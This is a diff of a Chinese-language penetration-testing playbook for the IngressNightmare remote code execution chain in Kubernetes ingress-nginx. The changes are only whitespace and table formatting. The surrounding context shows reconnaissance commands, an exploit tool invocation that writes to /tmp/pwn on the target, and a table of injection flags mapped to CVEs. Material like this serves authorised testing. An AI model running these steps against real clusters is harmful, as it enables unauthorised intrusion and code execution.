@@ -29,6 +29,7 @@ IngressNightmare 是一组**漏洞链**（CVE-2025-24514 / CVE-2025-1097 / CVE-2
 ## Phase 1: 前置条件确认
 
 ### 1.1 确认目标使用 ingress-nginx
+
 ```bash
 # 从集群外部
 nmap -sV -p 443,8443,80 TARGET_IP
@@ -41,6 +42,7 @@ env | grep -i ingress
 ```
 
 ### 1.2 定位 Admission Webhook
+
 ```bash
 # Admission webhook 默认监听 8443 端口
 # 从 Pod 网络内部探测
@@ -52,6 +54,7 @@ kubectl get pods -n ingress-nginx -o wide 2>/dev/null
 ```
 
 ### 1.3 定位 NGINX Uploader（请求缓存端点）
+
 ```bash
 # NGINX 监听在 80/443，需要能向其发送大请求
 # uploader 就是 ingress-nginx 的 HTTP 入口
@@ -78,7 +81,7 @@ ingressnightmare -m c -c 'id > /tmp/pwn' -i https://INGRESS:8443 -u http://UPLOA
 ### 2.2 注入变体选择
 
 | 注入方式 | 参数 | CVE |
-|----------|------|-----|
+| ---------- | ------ | ----- |
 | auth-url（默认） | `--is-auth-url` | CVE-2025-24514 |
 | auth-tls-match-cn | `--is-match-cn --auth-secret-name NAME` | CVE-2025-1097 |
 | mirror UID | `--is-mirror-uid` | CVE-2025-1098 |
@@ -110,7 +113,7 @@ kubectl auth can-i --list
 ## 工具速查
 
 | 工具 | 用途 | 安装 / 路径 |
-|------|------|-------------|
+| ------ | ------ | ------------- |
 | ingressnightmare | CVE-2025-1974 一体化 PoC（Go 编译，多平台） | `f8x -cloud` 安装到 PATH；arsenal 投递物在 `/pentest/arsenal/ingressnightmare/` |
 | kubectl | K8s 集群管理 | `f8x -cloud` |
 | nmap | 端口探测 | `apt install nmap` |
